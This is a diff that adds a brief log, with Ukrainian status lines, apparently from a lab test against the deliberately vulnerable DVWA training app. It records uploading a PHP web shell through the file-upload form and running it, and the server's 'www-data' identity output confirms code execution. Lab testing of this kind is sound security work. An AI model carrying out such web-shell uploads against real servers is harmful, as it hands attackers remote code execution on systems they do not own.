@@ -1,0 +1,36 @@
+[V-04] Завантаження v04shell.php у hackable/uploads/ (security=low)
+		../../hackable/uploads/v04shell.php succesfully uploaded!
+	
+
+	More Information
+	
+		https://owasp.org/www-community/vulnerabilities/Unrestricted_File_Upload
+		https://www.acunetix.com/websitesecurity/upload-forms-threat/
+	
+
+				
+				
+
+			
+
+			
+			
+
+			
+				  Username: adminSecurity Level: lowLocale: enSQLi DB: mysql
+			
+
+			
+
+				Damn Vulnerable Web Application (DVWA)
+				
+
+			
+
+		
+
+	
+
+[V-04] Виклик завантаженого файлу як PHP:
+V04MARKER:uid=33(www-data) gid=33(www-data) groups=33(www-data)
+[V-04] ПІДТВЕРДЖЕНО: завантажений PHP виконано сервером
